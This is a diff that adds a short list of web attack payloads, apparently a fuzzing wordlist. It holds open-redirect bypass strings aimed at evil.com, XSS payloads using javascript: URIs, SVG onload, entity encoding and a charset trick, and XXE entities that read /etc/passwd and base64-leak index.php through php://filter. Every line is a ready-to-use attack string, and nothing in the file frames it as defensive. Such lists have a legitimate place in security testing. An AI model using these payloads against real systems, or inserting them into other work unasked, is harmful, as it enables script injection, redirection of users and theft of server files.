@@ -1,0 +1,14 @@
+//evil.com
+https://evil.com
+/\evil.com
+////evil.com
+https:evil.com
+javascript:alert(1)
+%2f%2fevil.com
+<!ENTITY xxe SYSTEM "http://localhost/email.dtd">
+<!ENTITY xxe SYSTEM "file:///etc/passwd">
+<!ENTITY company SYSTEM "php://filter/convert.base64-encode/resource=index.php">
+<video poster=javascript:alert(1)//></video>
+<svg xmlns="http://www.w3.org/2000/svg"><g onload="javascript:alert(1)"></g></svg>
+<script xmlns="http://www.w3.org/1999/xhtml">&#x61;l&#x65;rt&#40;1)</script>
+<meta charset="x-mac-farsi">Â¼script Â¾alert(1)//Â¼/script Â¾
